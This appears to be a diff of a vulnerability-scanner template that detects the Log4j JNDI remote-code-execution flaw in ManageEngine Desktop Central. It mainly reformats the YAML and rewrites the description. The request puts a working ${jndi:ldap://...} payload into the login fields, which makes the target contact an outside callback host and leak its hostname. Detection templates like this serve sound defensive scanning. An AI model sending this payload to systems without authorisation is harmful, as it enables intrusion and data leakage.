@@ -4,10 +4,10 @@ info:
   name: Manage Engine Desktop Central - Remote Code Execution (Apache Log4j)
   author: shaikhyaser
   severity: critical
-  description: |
-    Manage Engine Endpoint Central (formerly Desktop Central) is susceptible to Log4j JNDI remote code execution. Endpoint Central is a Unified Endpoint Management (UEM) & Endpoint protection suite that helps manage and secure various network devices
+  description: |-
+    Manage Engine Endpoint Central has a critical Log4j vulnerability. This allows an attacker to execute malicious code, potentially gaining full control over the system, leading to data theft or disruption. The IT team should immediately apply vendor security updates or mitigation steps.
   reference:
-    - https://pitstop.manageengine.com/portal/en/community/topic/log4j-security-issue
+  - https://pitstop.manageengine.com/portal/en/community/topic/log4j-security-issue
   classification:
     cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H
     cvss-score: 10
@@ -26,42 +26,42 @@ variables:
   str: "{{rand_base(5)}}"
 
 http:
-  - raw:
-      - |
-        POST /two_fact_auth HTTP/1.1
-        Host: {{Hostname}}
-        Origin: {{RootURL}}
-        Referer: {{RootURL}}/configurations
-        Content-Type: application/x-www-form-urlencoded
+- raw:
+  - |
+    POST /two_fact_auth HTTP/1.1
+    Host: {{Hostname}}
+    Origin: {{RootURL}}
+    Referer: {{RootURL}}/configurations
+    Content-Type: application/x-www-form-urlencoded
 
-        j_username=${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.username.{{interactsh-url}}/{{str}}}&j_password=${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.username.{{interactsh-url}}/{{str}}}&otpTimeout=7&browserLocale=en_us&cacheNum=4&csrfPreventionSaltForFlashMessage=
+    j_username=${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.username.{{interactsh-url}}/{{str}}}&j_password=${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.username.{{interactsh-url}}/{{str}}}&otpTimeout=7&browserLocale=en_us&cacheNum=4&csrfPreventionSaltForFlashMessage=
 
-    matchers-condition: and
-    matchers:
-      - type: word
-        part: interactsh_protocol # Confirms the DNS Interaction
-        words:
-          - "dns"
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: interactsh_protocol     # Confirms the DNS Interaction
+    words:
+    - "dns"
 
-      - type: regex
-        part: interactsh_request
-        regex:
-          - '\d{6}\.([a-zA-Z0-9\.\-]+)\.([a-z0-9]+)\.([a-z0-9]+)\.([a-z0-9]+)\.\w+' # Print extracted ${:-{{rand1}}}${:-{{rand2}}}.${hostName} in output
+  - type: regex
+    part: interactsh_request
+    regex:
+    - '\d{6}\.([a-zA-Z0-9\.\-]+)\.([a-z0-9]+)\.([a-z0-9]+)\.([a-z0-9]+)\.\w+'       # Print extracted ${:-{{rand1}}}${:-{{rand2}}}.${hostName} in output
 
-    extractors:
-      - type: kval
-        kval:
-          - interactsh_ip # Print remote interaction IP in output
+  extractors:
+  - type: kval
+    kval:
+    - interactsh_ip       # Print remote interaction IP in output
 
-      - type: regex
-        group: 2
-        regex:
-          - '\d{6}\.([a-zA-Z0-9\.\-]+)\.([a-z0-9]+)\.([a-z0-9]+)\.([a-z0-9]+)\.\w+' # Print injection point in output
-        part: interactsh_request
+  - type: regex
+    group: 2
+    regex:
+    - '\d{6}\.([a-zA-Z0-9\.\-]+)\.([a-z0-9]+)\.([a-z0-9]+)\.([a-z0-9]+)\.\w+'       # Print injection point in output
+    part: interactsh_request
 
-      - type: regex
-        group: 1
-        regex:
-          - '\d{6}\.([a-zA-Z0-9\.\-]+)\.([a-z0-9]+)\.([a-z0-9]+)\.([a-z0-9]+)\.\w+' # Print extracted ${:-{{rand1}}}${:-{{rand2}}}.${hostName} in output
-        part: interactsh_request
+  - type: regex
+    group: 1
+    regex:
+    - '\d{6}\.([a-zA-Z0-9\.\-]+)\.([a-z0-9]+)\.([a-z0-9]+)\.([a-z0-9]+)\.\w+'       # Print extracted ${:-{{rand1}}}${:-{{rand2}}}.${hostName} in output
+    part: interactsh_request
 # digest: 4a0a004730450221008c7e99b73dc96a0937e78c9257d9f8f0116d67c34f134007ed65b22cae0a6b4402207b4df2573649cfbdfbae4b59af4abebaf1d88f0b421e404fab3ff1efbd6b10f5:922c64590222798bb761d5b6d8e72950
